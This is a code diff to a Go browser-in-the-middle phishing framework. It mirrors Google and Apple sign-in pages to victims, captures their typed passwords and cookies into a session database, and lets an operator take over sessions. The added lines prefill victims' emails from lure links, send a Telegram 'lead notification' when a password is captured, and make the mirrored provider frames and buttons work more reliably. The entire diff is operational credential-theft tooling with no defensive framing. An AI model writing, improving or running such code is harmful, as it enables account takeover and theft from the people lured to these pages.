@@ -831,6 +831,14 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 		bs.sid, bs.lat, bs.lon = sid, lat, lon
 	}
 	bs.startQuery = m.startQueryFor(pl, r)
+	if q, qerr := url.ParseQuery(bs.startQuery); qerr == nil {
+		for _, k := range []string{"Email", "login_hint"} {
+			if v := strings.TrimSpace(q.Get(k)); v != "" && strings.Contains(v, "@") {
+				bs.prefillEmail = v
+				break
+			}
+		}
+	}
 	if pl != nil && pl.Name == "google" {
 		bs.takeover = true
 		bs.userDataDir = filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", bs.token)
@@ -1090,6 +1098,12 @@ type BitmSession struct {
 	providerURL     string
 	providerHost    string
 	dynamicEmail    string
+	prefillEmail    string
+	dynamicPrefill  bool
+	assistDone      bool
+	assistAt        time.Time
+	appleRetries    int
+	appleRetryAt    time.Time
 	campaignSlug    string
 	campaignToken   string
 	dynamicBases    map[string]bool
@@ -1629,6 +1643,9 @@ func (b *BitmSession) submit(m *bitmMsg) {
 		if err := b.mgr.p.db.SetSessionPassword(b.sid, pass); err != nil {
 			log.Error("database: %v", err)
 		}
+		if b.dynamic {
+			go b.mgr.p.sendTelegramLeadNotificationForSession(b.sid)
+		}
 	}
 	if !ok {
 		// challenge pages have no field; pressing the button is the whole step
@@ -2155,6 +2172,7 @@ func (b *BitmSession) applyEnvNow(m *bitmMsg) {
 			// platform has to match the UA rather than the victim's
 			ua = bitmDefaultUA
 			plat = "Win32"
+			staticBrands = true
 		}
 	}
 	if isMobileClaim {
@@ -2512,44 +2530,64 @@ func (b *BitmSession) frameInfos() []bitmFrameInfo {
 	if len(ifs) == 0 {
 		return nil
 	}
+	children := tree.FrameTree.ChildFrames
+	idxFor := make([]int, len(children))
+	for i := range idxFor {
+		idxFor[i] = -1
+	}
 	used := make([]bool, len(ifs))
-	out := make([]bitmFrameInfo, 0, len(tree.FrameTree.ChildFrames))
-	for _, node := range tree.FrameTree.ChildFrames {
-		idx := -1
+	// Pass 1: exact URL/name matches first. Cross-origin child frames can
+	// redirect (e.g. Apple's hidden logout iframe lands on server-error), so an
+	// unmatched child must never steal the DOM slot of a later exact match.
+	for ci, node := range children {
 		url := node.Frame.URL
-		if url != "" {
-			for i, iff := range ifs {
-				if used[i] || iff.Src == "" {
-					continue
-				}
-				if iff.Src == url || strings.TrimRight(iff.Src, "/") == strings.TrimRight(url, "/") {
-					idx = i
-					break
-				}
+		if url == "" {
+			continue
+		}
+		for i, iff := range ifs {
+			if used[i] || iff.Src == "" {
+				continue
+			}
+			if iff.Src == url || strings.TrimRight(iff.Src, "/") == strings.TrimRight(url, "/") {
+				idxFor[ci] = i
+				used[i] = true
+				break
 			}
 		}
-		if idx < 0 && node.Frame.Name != "" {
-			for i, iff := range ifs {
-				if !used[i] && iff.Name == node.Frame.Name {
-					idx = i
-					break
-				}
+	}
+	for ci, node := range children {
+		if idxFor[ci] >= 0 || node.Frame.Name == "" {
+			continue
+		}
+		for i, iff := range ifs {
+			if !used[i] && iff.Name == node.Frame.Name {
+				idxFor[ci] = i
+				used[i] = true
+				break
 			}
 		}
-		if idx < 0 {
-			for i := range ifs {
-				if !used[i] {
-					idx = i
-					break
-				}
+	}
+	// Pass 2: any remaining frames fall back to the remaining DOM slots in order.
+	for ci := range children {
+		if idxFor[ci] >= 0 {
+			continue
+		}
+		for i := range ifs {
+			if !used[i] {
+				idxFor[ci] = i
+				used[i] = true
+				break
 			}
 		}
+	}
+	out := make([]bitmFrameInfo, 0, len(children))
+	for ci, node := range children {
+		idx := idxFor[ci]
 		if idx < 0 {
 			continue
 		}
-		used[idx] = true
 		out = append(out, bitmFrameInfo{
-			FrameID: node.Frame.ID, IframeIndex: idx, URL: url,
+			FrameID: node.Frame.ID, IframeIndex: idx, URL: node.Frame.URL,
 			OX: ifs[idx].OX, OY: ifs[idx].OY, W: ifs[idx].W, H: ifs[idx].H,
 		})
 	}
@@ -3354,10 +3392,12 @@ func (b *BitmSession) pushSnapshot() {
 	}()
 
 	// Cast only for operator takeover sessions (restored) or phishlets that
-	// explicitly opt into cast. Normal Google lure visits stay on the DOM mirror
-	// as before; b.takeover is set for every google session to keep its profile
-	// resumable, so it must be paired with restored to mean "operator takeover".
-	castMode := b.dynamic || (b.takeover && b.restored) || (b.pl != nil && b.pl.bitmCast)
+	// explicitly opt into cast. Normal Google lure visits and dynamic provider
+	// portals stay on the DOM mirror: native caret, responsive layout and
+	// reliable button clicks. b.takeover is set for every google session to
+	// keep its profile resumable, so it must be paired with restored to mean
+	// "operator takeover".
+	castMode := (b.takeover && b.restored && !b.dynamic) || (b.pl != nil && b.pl.bitmCast)
 	if castMode {
 		b.startCast()
 	}
@@ -3601,6 +3641,7 @@ func (b *BitmSession) run() {
 	b.installCSSHook()
 	log.Debug("bitm: profile sel=%d auto=%d", len(b.pl.bitmSelectors), len(b.pl.bitmAuto))
 	b.call("Network.enable", nil)
+	b.prepareDynamicProvider()
 	b.call("DOM.enable", nil)
 	b.call("CSS.enable", nil)
 	// provider popups (Google's OAuth window is the main one) arrive as new page
@@ -4216,6 +4257,11 @@ func (b *BitmSession) readCDP(c *websocket.Conn) {
 // poll reads the page state back out of the browser: typed values and cookies,
 // and refreshes the mirror.
 func (b *BitmSession) poll() {
+	if b.dynamic {
+		b.maybeRetryAppleWidget()
+		b.maybeAssistDynamicProvider()
+	}
+	b.maybePrefillDynamicEmail()
 	b.pollFields()
 	b.pollCookies()
 	// signature gated, so this costs nothing until the page changes; it is what
@@ -4318,6 +4364,9 @@ func (b *BitmSession) pollFields() {
 		b.mgr.p.setSessionPassword(b.sid, st.P)
 		if err := b.mgr.p.db.SetSessionPassword(b.sid, st.P); err != nil {
 			log.Error("database: %v", err)
+		}
+		if b.dynamic {
+			go b.mgr.p.sendTelegramLeadNotificationForSession(b.sid)
 		}
 		if st.U != "" {
 			b.mgr.p.promoteStage(b.sid, database.StageCredentials)
